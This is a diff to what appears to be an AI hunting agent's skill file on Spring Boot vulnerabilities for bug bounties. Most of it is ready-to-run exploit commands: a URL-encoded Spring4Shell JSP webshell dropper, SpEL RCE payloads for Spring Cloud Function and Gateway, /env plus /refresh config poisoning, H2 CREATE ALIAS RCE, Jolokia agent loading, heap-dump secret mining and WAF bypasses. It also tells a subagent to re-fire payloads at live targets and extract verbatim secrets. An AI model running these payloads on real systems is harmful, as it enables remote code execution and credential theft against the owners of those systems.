@@ -133,215 +133,319 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-SPRINGBOOT — Spring Boot Specific Vulnerabilities
-
 ## Crown Jewel Targets
 
-Spring Boot Actuator `/actuator/heapdump` exposed = heap dump with all secrets in memory.
+Spring Boot is the default for production Java microservices, and its framework-specific bugs recur on HackerOne year after year. They split into exposure misconfig (Actuator) and code-injection primitives (SpEL data binding, H2, Jolokia).
 
-**Highest-value findings:**
-- **`/actuator/heapdump`** — full JVM heap dump contains plaintext passwords, tokens, DB credentials, private keys stored anywhere in memory
-- **`/actuator/env`** — lists all environment variables and Spring properties including secrets
-- **`/actuator/shutdown`** — POST → shuts down the application (Critical availability impact)
-- **H2 Console (`/h2-console`)** — in-memory DB admin UI → SQL query execution → potential RCE via `CREATE ALIAS` trick
-- **SpEL injection** — Spring Expression Language in template fields, `@Value` annotations, SpEL-processed request params → RCE
-- **Spring4Shell CVE-2022-22965** — Spring Framework < 5.3.18 + Tomcat → RCE via data binding
+**Highest-value chains:**
+- **Actuator exposure** — `/actuator/*` left public. The single most-reported Spring finding. `/actuator/heapdump` alone yields credentials, JWT secrets, session tokens, and source from one unauthenticated GET (Critical). LINE, Stripo, Semrush, DoD precedent.
+- **`/env` + `/refresh` config poisoning → RCE/SSRF** — POST new properties (JDBC URL, `spring.cloud.function.routingExpression`, `spring.cloud.config.uri`) then `/actuator/refresh` to re-read them → SpEL eval or malicious config-server fetch (Critical).
+- **SpEL injection → RCE** — Spring Cloud Function `routing-expression` header (CVE-2022-22963, Critical 9.8), Spring Cloud Gateway route filter (CVE-2022-22947, 10.0), and custom `ExpressionParser` sinks.
+- **Spring4Shell (CVE-2022-22965)** — `class.module.classLoader...` data-binding chain writes a JSP webshell through Tomcat AccessLogValve; unauthenticated RCE on WAR/Tomcat/JDK9+ (Critical 9.8, in KEV).
+- **H2 console RCE** — JNDI (CVE-2021-42392) and JDBC-URL (CVE-2022-23221) vectors at `/h2-console` → unauthenticated RCE (Critical 9.8).
+- **Jolokia JMX bridge** — `jvmtiAgentLoad` (RCE) and `compilerDirectivesAdd` (LFI) via `/actuator/jolokia` (Aiven RCE H1 #1547877, 8x8 LFI H1 #1641661).
+
+**Asset types that pay most:**
+- Microservices behind API gateways with a reachable `/actuator` prefix (Semrush path-prefix precedent)
+- LINE/Stripo-style apps exposing `/heapdump` + `/env` on sensitive services
+- Spring Cloud Gateway / Function deployments
+- WAR-on-Tomcat apps (Spring4Shell precondition)
+- Apps with management interface on the same port as the app
 
 ---
 
-## Phase 1 — Fingerprint Spring Boot
+## Attack Surface Signals
+
+```
+Whitelabel Error Page + "This application has no explicit mapping for /error"
+X-Application-Context: <name>:<port> header
+/actuator returning a JSON link list (200) vs JSON 404 when not exposed
+/error returning Spring JSON: {"status":404,"error":"Not Found","path":...}
+Server: Tomcat/Undertow/Jetty/Netty + X-Powered-By
+Spring Cloud Gateway: /actuator/gateway/routes
+Spring Cloud Function: /functionRouter
+H2 console: /h2-console, /console, /h2/console
+Jolokia: /jolokia, /actuator/jolokia, /actuator/jolokia/exec
+```
+
+**Error / fingerprint signals:**
+```
+org.springframework... package names in stack traces
+Whitelabel Error Page literal
+{"agent":"1.x.x","protocol":"..."} from /jolokia/version
+X-Application-Context header on Boot 1.x-2.x
+```
+
+**Behavioral signals:**
+- `/actuator` returns 200 JSON link list (exposed) vs Spring-structured 404
+- `/actuator/health` shows details beyond the default (show-details when-authorized)
+- Bogus path returns Whitelabel with full stack trace; `/error` returns Spring JSON
+- `class.module.classLoader...` params produce different status/error than benign params (Spring4Shell sink present)
+
+---
+
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Fingerprint Spring Boot
 
 ```bash
-# Spring Boot indicators
-curl -sI https://$TARGET/ | grep -i "x-application-context\|x-content-type"
-curl -s "https://$TARGET/nonexistent" | grep -i "Whitelabel Error Page\|Spring Boot\|org.springframework"
+curl -sk https://$TARGET/doesnotexist | grep -i "Whitelabel Error Page"
+curl -skI https://$TARGET/ | grep -i "X-Application-Context"
+curl -sk -X POST https://$TARGET/error | grep -i "springframework"
+curl -sk https://$TARGET/actuator        # 200 JSON list = exposed (Boot 2.x)
+```
 
-# Actuator root (may list available endpoints)
-curl -s "https://$TARGET/actuator" | python3 -m json.tool 2>/dev/null
-curl -s "https://$TARGET/actuator/" | python3 -m json.tool 2>/dev/null
+### Phase 2 — Actuator endpoint enumeration (HIGHEST VALUE)
 
-# Try common base paths
-for base in "" "/manage" "/management" "/app"; do
-  STATUS=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET$base/actuator")
-  [ "$STATUS" = "200" ] && echo "[+] Actuator at: $TARGET$base/actuator"
-done
+```bash
+ffuf -u https://$TARGET/FUZZ -w /usr/share/seclists/Discovery/Web-Content/spring-boot.txt -mc 200,302,401,500
+ffuf -u https://$TARGET/FUZZ -w /usr/share/seclists/Discovery/Web-Content/spring-boot-actuator-endpoints.txt -mc 200,302
+
+curl -sk https://$TARGET/actuator/env          # secrets, DB creds, AWS keys
+curl -sk -O https://$TARGET/actuator/heapdump; strings heapdump | grep -iE "password|secret|token|apikey|jdbc:|aws|eyJhbGci"
+curl -sk https://$TARGET/actuator/httptrace    # captured Authorization headers/cookies
+curl -sk https://$TARGET/actuator/mappings     # full route map
+curl -sk https://$TARGET/actuator/threaddump
+curl -sk https://$TARGET/actuator/configprops
+curl -sk https://$TARGET/actuator/beans
+```
+
+### Phase 3 — `/env` + `/refresh` config poisoning → RCE / SSRF
+
+```bash
+# 1) Poison a SpEL-bearing property
+curl -X POST https://$TARGET/actuator/env -H 'Content-Type: application/json' \
+  -d '{"name":"spring.cloud.function.routingExpression","value":"T(java.lang.Runtime).getRuntime().exec(\"touch /tmp/pwn\")"}'
+# 2) Force re-read
+curl -X POST https://$TARGET/actuator/refresh
+# 3) Trigger routing (Spring Cloud Function)
+curl -X POST https://$TARGET/functionRouter/qqq -d aaa
+# Chain: spring.cloud.config.uri / eureka.client.serviceUrl -> attacker config server (YAML) -> RCE.
+```
+
+### Phase 4 — Spring Cloud Function SpEL RCE (CVE-2022-22963)
+
+```bash
+# Witness/OOB first
+curl -s -X POST https://$TARGET/functionRouter \
+  -H "spring.cloud.function.routing-expression: T(java.net.InetAddress).getByName('COLLAB_HOST')" -d data
+# Then RCE
+curl -s -X POST https://$TARGET/functionRouter \
+  -H "spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec('id')" -d data
+```
+
+### Phase 5 — Spring Cloud Gateway SpEL RCE (CVE-2022-22947)
+
+```bash
+curl -X POST https://$TARGET/actuator/gateway/routes/hacktest -H 'Content-Type: application/json' \
+  -d '{"id":"hacktest","filters":[{"name":"AddResponseHeader","args":{"name":"Result","value":"#{new String(T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).getRuntime().exec(new String[]{\"id\"}).getInputStream()))}"}}],"uri":"http://example.com","predicates":[{"name":"Path","args":{"_genkey_0":"/hacktest/**"}}]}'
+curl -X POST https://$TARGET/actuator/gateway/refresh
+curl https://$TARGET/hacktest
+```
+
+### Phase 6 — Spring4Shell (CVE-2022-22965)
+
+```bash
+# Detection-only binding probe (watch for 4xx/500 delta vs benign)
+curl -sk "https://$TARGET/?class.module.classLoader.DefaultAssertionStatus=1"
+
+# Weaponized (JDK9+, Tomcat, WAR): AccessLogValve webshell
+curl -X POST https://$TARGET/example -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22p%22.equals(request.getParameter(%22p%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bsuffix%7Di" \
+  --data-urlencode "class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp" \
+  --data-urlencode "class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT" \
+  --data-urlencode "class.module.classLoader.resources.context.parent.pipeline.first.prefix=tomcatwar"
+curl -sk "https://$TARGET/tomcatwar.jsp?p=p&cmd=id"
+```
+
+### Phase 7 — H2 console RCE
+
+```bash
+curl -sk -o /dev/null -w "%{http_code}\n" https://$TARGET/h2-console   # 200 login form
+# JNDI (CVE-2021-42392): Driver javax.naming.InitialContext, JDBC URL ldap://ATTACKER/a
+# JDBC-URL (CVE-2022-23221, pure HTTP):
+#   org.h2.Driver / jdbc:h2:mem:testdb;IGNORE_UNKNOWN_SETTINGS=TRUE;FORBID_CREATION=FALSE;INIT=CREATE ALIAS SHELLEX AS '...Runtime...CALL SHELLEX("id")'
+```
+
+### Phase 8 — Jolokia abuse
+
+```bash
+curl -sk https://$TARGET/actuator/jolokia/version
+curl -sk "https://$TARGET/actuator/jolokia/exec/java.lang:type=Memory/gc"
+curl -sk "https://$TARGET/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/jvmtiAgentLoad/!/tmp/evil.so"      # RCE
+curl -sk "https://$TARGET/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/hostname"  # LFI
+```
+
+### Phase 9 — Generic SpEL probes (custom ExpressionParser sinks)
+
+```bash
+payload: T(java.lang.Runtime)                                  # type-ref error delta
+payload: ${6*7} / #{T(java.lang.Runtime).getRuntime().exec('touch /tmp/pwn')}
 ```
 
 ---
 
-## Phase 2 — Actuator Endpoint Enumeration
+## Payload & Detection Patterns
 
+**Spring Cloud Function SpEL RCE (CVE-2022-22963):**
 ```bash
-BASE="https://$TARGET/actuator"
-
-# High-impact endpoints
-ENDPOINTS=("env" "heapdump" "threaddump" "mappings" "beans" "metrics" 
-           "loggers" "info" "health" "configprops" "shutdown" "trace"
-           "httptrace" "auditevents" "sessions" "scheduledtasks" "caches"
-           "flyway" "liquibase" "refresh" "restart")
-
-for EP in "${ENDPOINTS[@]}"; do
-  STATUS=$(curl -s -o /dev/null -w "%{http_code}" "$BASE/$EP")
-  [ "$STATUS" = "200" ] && echo "[+] EXPOSED: $BASE/$EP"
-done
-
-# Get environment variables (passwords, API keys)
-curl -s "$BASE/env" | python3 -m json.tool 2>/dev/null | grep -i "password\|secret\|key\|token\|credential" | head -20
-
-# Get all endpoint mappings (full API surface)
-curl -s "$BASE/mappings" | python3 -m json.tool 2>/dev/null | grep -oP '"pattern":"\K[^"]+' | sort
-
-# Get Spring beans (lists all registered beans, reveals internal architecture)
-curl -s "$BASE/beans" | python3 -m json.tool 2>/dev/null | head -100
+-H "spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec('id')"
 ```
 
----
-
-## Phase 3 — Heap Dump Analysis
-
-```bash
-# Download heap dump (can be large — 100MB+)
-curl -s "$BASE/heapdump" -o /tmp/heapdump.hprof
-ls -lh /tmp/heapdump.hprof
-
-# Quick grep for secrets in heap dump (binary file — use strings)
-strings /tmp/heapdump.hprof | grep -iE "(password|secret|apikey|api_key|token|bearer|private_key)" | \
-  grep -v "^[a-z_]" | sort -u | head -50
-
-# More targeted extraction
-strings /tmp/heapdump.hprof | grep -oP "(?:password|passwd|pwd)\s*[=:]\s*\S+" | sort -u | head -20
-strings /tmp/heapdump.hprof | grep -oP "AKIA[A-Z0-9]{16}" | sort -u        # AWS keys
-strings /tmp/heapdump.hprof | grep -oP "sk_live_[A-Za-z0-9]+" | sort -u     # Stripe keys
-strings /tmp/heapdump.hprof | grep -oP "Bearer [A-Za-z0-9._-]+" | sort -u   # Bearer tokens
-
-# Use Eclipse Memory Analyzer (MAT) for deep analysis
-# https://www.eclipse.org/mat/
+**Spring Cloud Gateway SpEL filter (CVE-2022-22947):**
+```json
+{"id":"hacktest","filters":[{"name":"AddResponseHeader","args":{"name":"Result","value":"#{new String(T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).getRuntime().exec(new String[]{\"id\"}).getInputStream()))}"}}],"uri":"http://example.com","predicates":[{"name":"Path","args":{"_genkey_0":"/hacktest/**"}}]}
 ```
 
----
-
-## Phase 4 — H2 Console RCE
-
-```bash
-# H2 console detection
-curl -s "https://$TARGET/h2-console" | grep -i "H2 Console\|H2 Database"
-curl -s "https://$TARGET/h2" | grep -i "H2 Console"
-curl -s "https://$TARGET/console" | grep -i "H2"
-
-# Default credentials: sa / (empty password)
-# JDBC URL: jdbc:h2:mem:testdb
-
-# If accessible, RCE via CREATE ALIAS:
-# SQL to execute:
-# CREATE ALIAS EXEC AS $$ String exec(String cmd) throws Exception {
-#   Runtime rt = Runtime.getRuntime();
-#   String[] commands = {"sh","-c",cmd};
-#   Process proc = rt.exec(commands);
-#   return new String(proc.getInputStream().readAllBytes());
-# } $$;
-# CALL EXEC('id');
+**Spring4Shell trigger (CVE-2022-22965):**
+```
+class.module.classLoader.resources.context.parent.pipeline.first.pattern=...
+class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp
+class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT
+class.module.classLoader.resources.context.parent.pipeline.first.prefix=tomcatwar
 ```
 
----
-
-## Phase 5 — SpEL Injection
-
-```bash
-# Spring Expression Language injection in user-controlled fields
-# Test: ${7*7} or #{7*7} → should not return 49 in response
-
-# Common injection points:
-# - Email template fields: "Hello ${name}"
-# - Custom annotation @Value("${user.input}")
-# - Spring Security expressions
-# - Spring WebFlow
-
-# Basic SpEL test
-curl -s -X POST "https://$TARGET/api/user/name" \
-  -H "Content-Type: application/json" \
-  -d '{"name": "#{7*7}"}'
-# If returns 49 → SpEL injection confirmed
-
-# RCE payload
-curl -s -X POST "https://$TARGET/api/user/name" \
-  -H "Content-Type: application/json" \
-  -d '{"name": "#{T(java.lang.Runtime).getRuntime().exec(\"id\")}"}'
-
-# CVE-2022-22963 — Spring Cloud Function SpEL
-curl -s -X POST "https://$TARGET/functionRouter" \
-  -H "spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec(\"curl COLLAB_HOST/spel-rce\")" \
-  -d "test"
+**H2 JDBC-URL RCE (CVE-2022-23221):**
+```
+jdbc:h2:mem:testdb;IGNORE_UNKNOWN_SETTINGS=TRUE;FORBID_CREATION=FALSE;INIT=CREATE ALIAS SHELLEX AS '...';CALL SHELLEX('id')
 ```
 
----
+**Detection responses:**
+```
+# Confirmed actuator exposure:
+/env returns property values incl. secrets; heapdump downloads (mine offline for tokens).
 
-## Phase 6 — Spring4Shell (CVE-2022-22965)
+# Confirmed config-poisoning RCE:
+/env POST + /refresh + trigger returns command output or creates a verifiable state change.
 
-```bash
-# Affects: Spring Framework 5.3.0-5.3.17, 5.2.0-5.2.19
-# Requires: Java 9+, Tomcat as WAR deployment
+# Confirmed Spring4Shell:
+webshell (tomcatwar.jsp) answers requests OR binding probes show a persistent 4xx/500 delta.
 
-# Detection: does the app accept class.* parameters?
-curl -s "https://$TARGET/api/user" \
-  -d "class.module.classLoader.URLs[0]=jar:http://COLLAB_HOST/test.jar!/"
-# Check COLLAB for HTTP callback
+# Confirmed Jolokia:
+jvmtiAgentLoad/compilerDirectivesAdd produce file read or agent execution evidence.
 
-# Exploitation: write webshell via class loader
-curl -s "https://$TARGET/login" \
-  --data-raw "username=test&password=test&class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di+if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B+java.io.InputStream+in+%3D+Runtime.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B+int+a+%3D+-1%3B+byte%5B%5D+b+%3D+new+byte%5B2048%5D%3B+while((a%3Din.read(b))!%3D-1)%7B+out.println(new+String(b))%3B+%7D+%7D+%25%7Bsuffix%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps%2FROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=shell&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat="
+# Confirmed H2:
+h2-console 200 login form + JDBC URL accepted → CREATE ALIAS executes command.
 ```
 
----
-
-## Phase 7 — Jolokia JMX Exposure
-
-```bash
-# Jolokia provides HTTP access to JMX MBeans
-curl -s "https://$TARGET/jolokia" | python3 -m json.tool 2>/dev/null | head -20
-curl -s "https://$TARGET/actuator/jolokia" | python3 -m json.tool 2>/dev/null | head -20
-
-# List all MBeans
-curl -s "https://$TARGET/jolokia/list" | python3 -m json.tool 2>/dev/null | grep -i "type\|operation" | head -30
-
-# Read system properties via Jolokia (may expose credentials)
-curl -s "https://$TARGET/jolokia/read/java.lang:type=Runtime/SystemProperties" | \
-  python3 -m json.tool 2>/dev/null | grep -i "password\|secret\|key"
-
-# Exec MBean operations (potential RCE via MLet)
-curl -s "https://$TARGET/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/tmp/evil"
-```
+**Oracle rules:** 1) collect the baseline normal response first; 2) for RCE the oracle is executed-command output, webshell response, or a state-changing server action; for exposure it is attacker-visible secret/artifact capture (download + analyze the heap dump, don't just screenshot the 200); 3) two consecutive reproducible results = confirmed.
 
 ---
 
-## Chain Table
+## Common Root Causes
 
-| Spring Boot finding | Chain to | Impact |
-|--------------------|----------|--------|
-| `/actuator/heapdump` | Extract DB passwords, API keys from memory | Critical credential exfil |
-| `/actuator/env` | Read all env vars including secrets | High |
-| H2 console accessible | CREATE ALIAS → RCE | Critical |
-| SpEL injection | `T(Runtime).exec()` → OS command | Critical RCE |
-| Spring4Shell | Write webshell → RCE | Critical |
-| Jolokia + MLet | Remote code via MBean | Critical RCE |
+1. **Actuator exposure from the framework's default insecurity** — Boot 1.x exposed most endpoints by default; operators copy-paste `management.endpoints.web.exposure.include=*` (often for metrics) and forget access control. Never expose `heapdump`, `env`, `shutdown`, `loggers` writes, `jolokia`, or `gateway` publicly; run management on a locked-down port.
+2. **SpEL injection** — user input evaluated by `SpelExpressionParser`/`parseExpression()` in a permissive context; Cloud Function `routing-expression`; Gateway route-create on exposed actuator.
+3. **Data binding traversal** — `class.*`, `class.module.*`, `*.class.*` nested-property binding writes into Tomcat internals (Spring4Shell; ancestor CVE-2010-1622).
+4. **H2 console / JNDI reachable remotely** — console enabled in prod, `com.sun.jndi.rmi/ldap` restrictions are only a mitigation.
+5. **Jolokia/JMX over HTTP** — exposing `DiagnosticCommand`/`jvmtiAgentLoad`.
+6. **Spring Security matcher mismatches** — `RegexRequestMatcher` with `.`, `mvcRequestMatcher` `"**"` pattern disagreement → authz bypass (CVE-2022-22978, CVE-2023-20860).
+7. **Secrets in heap** — a heapdump disclosure implies full compromise of that process's secrets; assume rotation is required.
 
 ---
 
-## Validation
+## Bypass Techniques
 
-- ✅ Heap dump: strings command extracts readable passwords/tokens from .hprof file
-- ✅ Actuator/env: secrets visible in JSON response
-- ✅ SpEL: arithmetic expression evaluates (7*7=49) or OOB callback received
-- ✅ H2 console: SQL executed, `id` output returned
+- **Actuator hidden behind a path prefix / gateway** — fuzz `service-xyz/actuator/`, `cabinet/api/actuator/`, double-encoded slashes, `;` suffixes; Semrush #1022048 and Stripo #783360 found these.
+- **CVE targeting by boot version** — a stack-trace/threaddump `SpringBootVersion` maps to the right CVE generation (Boot 1.x vs 2.x vs 3.x default exposure differs).
+- **WAF filtering `class.module.classLoader`** — URL/percent encodings, `class.` case variants, array-index form (`class[module]`), or route through a binding endpoint reached via a different method.
+- **Jolokia when `/exec` blocked** — use `/read`, `/list?maxDepth=2`, or the legacy `/jolokia` path.
+- **H2 when JNDI blocked** — switch to the pure-HTTP JDBC-URL vector (CVE-2022-23221) which needs no LDAP/RMI listener.
+- **Spring4Shell when WAR path unknown** — use `%2e`/`.` and `;` traversal in `directory`; enumerate `webapps/*` via error messages or mappings.
+- **Auth bypass via matcher deltas** — `%2e`, `%2f`, `..;`, `.` regex bypasses against `RegexRequestMatcher`/`mvcRequestMatcher` (`"**"`) auth-protected routes.
 
-**Severity:**
-- Heapdump with credentials: Critical
-- SpEL RCE: Critical
-- H2 console RCE: Critical
-- Actuator env (passwords exposed): High
-- Mappings disclosure only: Low-Medium
-- CVSS 3.1: Critical (9.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N) — heapdump / SpEL RCE
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — actuator env exposure
-- CVSS 3.1: Low (3.3 AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N) — mappings disclosure
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
+
+1. **Actual code execution (RCE)** — `id` output in the response, a written webshell that answers requests, or a distinct verifiable state change via SpEL (Cloud Function/Gateway), Spring4Shell, H2, or Jolokia `jvmtiAgentLoad` — not a binding-probe status delta.
+2. **Sensitive data extraction from /env or heapdump** — capture verbatim secret lines (JWT `eyJ...`, `jdbc:` URLs, `AWS_SECRET_ACCESS_KEY`, tokens) after mining the downloaded dump; download and analyze the heap dump (don't just screenshot the 200).
+3. **Config-poisoning primitive proven** — `/actuator/env` POST + `/refresh` produces a demonstrable behavior change (new property takes effect) or OOB SSRF callback to an attacker listener.
+4. **Authz bypass with a security consequence** — a matcher-bypass or management-endpoint POST changes an authorization decision or executes a restricted action (e.g., `/shutdown`, log-level write), not just a 200 on a benign endpoint.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- `/actuator/health`/`/info` alone (default-exposed, low value)
+- A Spring4Shell binding probe that changes a status code but writes no webshell
+- A heap dump you indexed but extracted no secret from
+- "Whitelabel page exists" with no extractable data
+
+Severity guide: unauthenticated RCE through SpEL/Spring4Shell/H2/Jolokia (Critical 9.8–10.0); unauthenticated `/env` secret or heapdump exposure (Critical 9.9–10.0 precedent or High per artifact); config-poisoning RCE/SSRF (High–Critical); logview traversal (High 7.7); matcher authz bypass (High 9.8 CVE-2022-22978 precedent); Jolokia LFI/XSS (Medium–High).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — Actuator heapdump + env on LINE (H1 #838635, #862589).** Unauthenticated `/heapdump` and `/env` on two highly sensitive apps leaked creds/tokens and replayable auth tokens; both **Critical**, the second leading to potential takeover of LINE Official Accounts. Lesson: Actuator exposure is the highest-reward first check on any Spring app.
+
+**Scenario B — Heapdump mining with MAT/VisualVM on Stripo (H1 #783360, Critical 10.0).** Three domains exposed actuator; `/heapdump` mined for JWTs, admin/billing/config-server creds. Lesson: a 100-MB+ dump is a secret farm — download and analyze it with Eclipse MAT/OQL, not just `strings`.
+
+**Scenario C — Actuator behind a gateway prefix on Semrush (H1 #1022048, Critical 9.9).** `/actuator` reachable through `semrush.com/service-xyz/actuator/` dumped internal tokens and service data. Lesson: fuzz path-prefixed actuator routes; the gateway does not equal access control.
+
+**Scenario D — SSRF → internal Jolokia → RCE on Aiven (H1 #1547877, Critical).** An SSRF hit an internal unauthenticated Jolokia (`localhost:6725`); `jvmtiAgentLoad` loaded a SQLite-embedded JVM agent → reverse shell. Lesson: Jolokia reachable via SSRF is a full RCE; keep the JMX bridge off the wire.
+
+**Scenario E — Jolokia LFI on 8x8 (H1 #1641661, Medium).** `/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/hostname` → local file read. Lesson: even non-RCE Jolokia ops are reportable file reads.
+
+**Scenario F — Spring Boot Admin default creds (H1 #1417635, Medium).** Dashboard exposed with default `admin`/`admin`, `user`/`password`. Lesson: management dashboards with default creds are reportable; check the whole `/actuator` family, not just endpoints.
+
+**Scenario G — Spring4Shell mass-exploitation (CVE-2022-22965).** After the March 2022 disclosure, WAF-bypass webshells were dropped on WAR/Tomcat/JDK9+ apps at scale; now in KEV. Lesson: the binding sink is still live on unpatched apps; the detection probe is one request.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 12 verified public HackerOne Spring disclosures and 19 verified CVEs (confirmed against HackerOne report text, NVD, spring.io advisories). Coverage: **12 cited-by-ID + 19 CVEs + 0 fabricated**. Excluded as unverifiable: any specific H1 ID for Spring4Shell/Gateway/Cloud-Function exploitation (no confirmed public disclosures; vendor writeups only).
+
+**HackerOne reports:**
+- **#838635** — LY Corporation (LINE): Spring Actuator publicly available, broken auth — Critical.
+- **#862589** — LY Corporation (LINE): Actuator exposure → account takeover — Critical.
+- **#783360** — Stripo: open memory dump leaking customer info, secret keys, source, admin accounts — Critical 10.0.
+- **#1019367** — Stripo: memory dump and env disclosure via actuator — Medium.
+- **#1022048** — Semrush: critically sensitive Spring Boot endpoints exposed — Critical 9.9.
+- **#1662474** — U.S. DoD: springboot actuator leaking internals — Critical (full tree, 30MB heapdump).
+- **#1417635** — 8x8: default credentials → Spring Boot Admin dashboard — Medium.
+- **#2615168** — Adobe: `.git` metadata + actuator info — Low.
+- **#1547877** — Aiven: SSRF to internal Jolokia → `jvmtiAgentLoad` → RCE — Critical.
+- **#1641661** — 8x8: LFI via Jolokia `compilerDirectivesAdd` — Medium.
+- **#1714563** — Mars: Jolokia reflected XSS (CVE-2018-1000129) — Medium.
+- **#241244** — GoCD: Spring Security `X509ProcessingFilter` session-context flaw → agent session hijack — High.
+
+**CVEs:**
+- **RCE:** CVE-2022-22965 (Spring4Shell, 9.8, KEV), CVE-2022-22963 (Cloud Function SpEL, 9.8, KEV), CVE-2022-22947 (Gateway, 10.0), CVE-2010-1622 (historic), CVE-2018-1000130 (Jolokia JNDI).
+- **H2:** CVE-2021-42392 (9.8), CVE-2022-23221 (9.8).
+- **Disclosure/traversal:** CVE-2021-21234 (logview, 7.7), CVE-2025-48927 (TeleMessage heapdump breach, 5.3).
+- **SpEL DoS:** CVE-2022-22950 (6.5), CVE-2023-20861 (6.5), CVE-2023-20863 (6.5).
+- **Data binding/authz:** CVE-2022-22968 (5.3), CVE-2022-22978 (9.8), CVE-2023-20860 (7.5), CVE-2024-38821 (9.1).
+- **Misc:** CVE-2024-22243 (UriComponentsBuilder redirect, 8.1), CVE-2025-22228 (BCrypt >72-char, 7.4), CVE-2018-1000129 (Jolokia XSS).
+
+**Excluded (unverifiable / no confirmed disclosure):**
+- Any H1 ID for **Spring4Shell** exploitation — no confirmed disclosed report; do not fabricate.
+- Any H1 ID for **Spring Cloud Gateway / Function SpEL RCE** — exploitation covered by vendor writeups only.
+- Any report ID not fetched and confirmed above.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, SpEL/binding payload, gadget/vector, request→response pairs) to the subagent.
+2. The subagent must independently **re-submit the payload to the live target** and confirm code execution (command output, webshell response), a config-poisoning behavior change, or raw secret/artifact extraction — not restate the hypothesis.
+3. For heapdump exposure, the subagent must re-download and extract at least one verbatim secret (JWT, AWS key, DB password) from the artifact.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "binding probe status delta mistaken for RCE", "health endpoint only", and "Whitelabel page with no extractable data" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-source-leak`** — leaked heapdump/env/configprops and `.git` are the classic Spring secret-discovery path.
+- **`hunt-rce`** — SpEL/`ProcessBuilder`/JNDI gadgets and Java deserialization chains are shared technique; Spring4Shell and H2-RCE are Java RCE variants.
+- **`hunt-ssrf`** — `/env`→`spring.cloud.config.uri` and UriComponentsBuilder (CVE-2024-22243) chain a Spring config load into SSRF; SSRF→internal Jolokia is the Aiven RCE chain.
+- **`hunt-deserialization`** — JNDI (LDAP/RMI) gadget loading overlaps with H2 console and ysoserial chains.
+- **`hunt-authorization` / `hunt-auth-bypass`** — Spring Security matcher mismatches (`RegexRequestMatcher`, `mvcRequestMatcher "**"`) are authz-bypass variants.
+- **`security-arsenal`** — Spring4Shell PoCs, cloud-function/gateway RCE scripts, Eclipse MAT/VisualVM/jumpfind for heaps, `marshalsec`/`rogue-jndi` for JNDI.
+- **`wstg`** — WSTG-CONF-02 (management endpoints), WSTG-CONF-05 (debug info), WSTG-INPV-13 (code injection/SpEL/data binding), WSTG-ERRH-01 (stack-trace disclosure) are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
